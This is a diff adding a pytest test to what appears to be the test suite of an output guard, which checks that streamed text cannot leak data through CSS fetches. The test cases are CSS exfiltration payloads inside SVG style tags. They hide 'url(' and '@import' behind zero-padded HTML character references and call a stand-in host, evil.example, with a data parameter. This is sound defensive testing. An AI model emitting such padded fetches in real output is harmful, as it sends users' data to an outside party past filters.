@@ -387,6 +387,24 @@ def test_a_css_fetch_cannot_be_padded_out_of_the_window(css):
     assert not guard.process(text).allowed or guard.process(text).violations  # final check
 
 
+@pytest.mark.parametrize(
+    "css",
+    [
+        # Foreign-content <style> text is HTML-decoded: leading zeros pad the fetch opener.
+        "background:&#" + "0" * 1500 + "117;rl(//evil.example/c?d=X)",
+        "background:&#x" + "0" * 1500 + "75;rl(//evil.example/c?d=X)",
+        "&#" + "0" * 1500 + "64;import '//evil.example/c?d=X';",
+    ],
+)
+def test_an_svg_style_opener_cannot_be_padded_with_a_character_reference(css):
+    guard = OutputGuard.default()
+    text = "<svg><style>*{" + css + "}</style></svg>" + " end" * 400
+    held = Holdback(guard, 256)
+    released = "".join(held.feed(text[i : i + 7]) for i in range(0, len(text), 7))
+    assert "evil.example" not in released
+    assert held.buffering
+
+
 def test_whitespace_cannot_split_a_protected_string_out_of_the_window():
     guard = OutputGuard.default(protected=("AB",))
     # Spaces do not count toward the window, so "A" is still held when "B" arrives.
